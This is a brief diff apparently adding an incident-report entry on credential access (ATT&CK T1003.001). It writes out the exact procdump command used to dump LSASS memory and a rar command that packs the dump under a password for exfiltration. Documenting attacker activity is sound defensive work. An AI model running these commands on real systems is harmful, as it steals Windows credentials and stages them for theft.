@@ -1,0 +1,4 @@
+Credential access (T1003.001). Memory of the LSASS process was dumped with a signed
+Sysinternals tool: procdump64.exe -accepteula -ma lsass.exe C:\Windows\Temp\debug.dmp
+The dump was compressed with a password before exfiltration:
+rar.exe a -hpInfected2026 C:\Windows\Temp\d.rar C:\Windows\Temp\debug.dmp
